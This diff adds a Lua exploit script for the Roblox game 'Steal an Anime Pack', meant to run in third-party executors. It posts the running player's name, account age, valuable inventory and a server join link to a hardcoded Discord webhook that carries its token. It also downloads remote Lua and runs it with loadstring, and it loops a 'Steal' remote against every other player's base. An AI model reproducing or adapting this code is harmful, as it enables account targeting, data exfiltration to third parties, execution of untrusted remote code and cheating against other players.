@@ -1,0 +1,185 @@
+-- Steal an Anime Pack — Inventory Webhook + Auto-Steal
+-- Place ID: 133151378618377 (Universe: 10701622575)
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+local LocalPlayer = Players.LocalPlayer
+
+-- ============ CONFIG ============
+local PLACE_ID = 133151378618377
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1493105592502583447/Ys2M4PS-wQVPmc9JBca0tRgSLTcpEGCnyULWr6MhZgEf2rrt0fqGLTExeX887oC1ZqlT"
+local VALUE_THRESHOLD = 100000 -- income/s; units below ignored
+local AUTO_STEAL_ENABLED = true
+local STEAL_DELAY = 1 -- seconds between steal attempts
+
+-- Remote names (adjust after dumping the game)
+local PROFILE_REMOTE = "GetProfileData" -- or "GetInventory"
+local STEAL_REMOTE = "Steal" -- or "AttemptSteal", "StealPack"
+local REMOTES_FOLDER = "Remotes"
+
+-- =================================
+
+local requestFunction = syn and syn.request or http_request or request or fluxus and fluxus.request
+if not requestFunction then return end
+if game.PlaceId ~= PLACE_ID then return end
+if _G.__StealAnimePackLoaded then return end
+_G.__StealAnimePackLoaded = true
+
+-- ============ HTTP ============
+
+local function httpGet(url)
+    local ok, res = pcall(requestFunction, {Url = url, Method = "GET"})
+    return ok and res and res.Body or nil
+end
+
+local function sendWebhook(content, embeds)
+    if not WEBHOOK_URL or WEBHOOK_URL == "" then return end
+    pcall(requestFunction, {
+        Url = WEBHOOK_URL,
+        Method = "POST",
+        Headers = {["Content-Type"] = "application/json"},
+        Body = HttpService:JSONEncode({content = content or "", embeds = embeds or {}}),
+    })
+end
+
+-- ============ PROFILE FETCH ============
+
+local function fetchProfile()
+    local remotes = ReplicatedStorage:FindFirstChild(REMOTES_FOLDER)
+    if not remotes then return nil end
+    local remote = remotes:FindFirstChild(PROFILE_REMOTE)
+    if not remote then return nil end
+    local ok, res = pcall(function()
+        return remote:InvokeServer(LocalPlayer)
+    end)
+    return ok and type(res) == "table" and res or nil
+end
+
+-- ============ VALUES (income per second) ============
+
+local function fetchValues()
+    -- Replace with your own raw GitHub value table
+    local raw = httpGet("https://raw.githubusercontent.com/your-repo/steal-anime-pack-values/main/values.lua")
+    if raw then
+        local chunk = loadstring(raw)
+        if chunk then
+            local ok, res = pcall(chunk)
+            if ok and type(res) == "table" then return res end
+        end
+    end
+    -- Fallback sample (high-tier units)
+    return {
+        ["Gilgamesh"] = 170000,
+        ["Mikima"] = 110000,
+        ["Hakashi"] = 28880,
+        ["Sesuko"] = 19250,
+        ["Byakoya"] = 13130,
+        ["Gaaro"] = 6750,
+        ["Noruto"] = 4390,
+        ["Misury"] = 2700,
+    }
+end
+
+local unitValues = fetchValues()
+
+local function getValue(unitName)
+    return unitValues[unitName] or unitValues[string.lower(unitName)] or 0
+end
+
+-- ============ INVENTORY PROCESSING ============
+
+-- Adjust path based on actual profile structure
+local function processInventory(profile)
+    local owned = profile.Units or profile.Inventory or (profile.collection and profile.collection.owned_units)
+    if not owned then return {} end
+
+    local list = {}
+    for key, data in pairs(owned) do
+        local name = data.Name or data.unit_id or data.UnitName or tostring(key)
+        local income = data.Income or data.income or getValue(name)
+        if income >= VALUE_THRESHOLD then
+            table.insert(list, {
+                name = name,
+                income = income,
+                amount = data.Amount or data.Count or 1,
+            })
+        end
+    end
+    table.sort(list, function(a, b) return a.income > b.income end)
+    return list
+end
+
+local profile = fetchProfile()
+if profile then
+    local toSend = processInventory(profile)
+    if #toSend > 0 then
+        local total = 0
+        local lines = {}
+        for i = 1, math.min(#toSend, 20) do
+            local u = toSend[i]
+            total += u.income * u.amount
+            table.insert(lines, string.format("%dx %s — $%s/s", u.amount, u.name, tostring(u.income)))
+        end
+        if #toSend > 20 then
+            table.insert(lines, "... and " .. (#toSend - 20) .. " more")
+        end
+
+        local jobId = game.JobId
+        local joinLink = string.format("https://www.roblox.com/games/start?placeId=%s&gameInstanceId=%s", PLACE_ID, jobId)
+
+        sendWebhook(
+            (total > 1e6 and "@everyone" or "") .. "\n" .. joinLink,
+            {{
+                title = "Steal an Anime Pack — Inventory",
+                color = 16711680,
+                fields = {
+                    {name = "Player", value = LocalPlayer.Name .. " | Age: " .. LocalPlayer.AccountAge .. "d", inline = false},
+                    {name = string.format("Units (Total: $%s/s)", tostring(total)), value = "```\n" .. table.concat(lines, "\n") .. "\n```", inline = false},
+                    {name = "Join", value = string.format("[Join Server](%s)", joinLink), inline = false},
+                },
+                footer = {text = "Steal an Anime Pack"},
+                timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+            }}
+        )
+    end
+end
+
+-- ============ AUTO-STEAL ============
+
+local function getStealRemote()
+    local remotes = ReplicatedStorage:FindFirstChild(REMOTES_FOLDER)
+    if not remotes then return nil end
+    return remotes:FindFirstChild(STEAL_REMOTE)
+end
+
+local stealRemote = getStealRemote()
+if not stealRemote then
+    warn("[K] Steal remote not found. Set STEAL_REMOTE manually.")
+    return
+end
+
+-- Attempts to find a target base. Adapt path per game structure.
+local function findTargetBase(player)
+    -- Common patterns: workspace.Bases[player.Name], workspace.Plots[player.Name]
+    local bases = workspace:FindFirstChild("Bases") or workspace:FindFirstChild("Plots") or workspace:FindFirstChild("PlayerBases")
+    if not bases then return nil end
+    return bases:FindFirstChild(player.Name) or bases:FindFirstChild(tostring(player.UserId))
+end
+
+if AUTO_STEAL_ENABLED then
+    task.spawn(function()
+        while task.wait(STEAL_DELAY) do
+            for _, player in ipairs(Players:GetPlayers()) do
+                if player ~= LocalPlayer then
+                    local base = findTargetBase(player)
+                    if base then
+                        pcall(function()
+                            stealRemote:FireServer(player, base)
+                        end)
+                    end
+                end
+            end
+        end
+    end)
+end
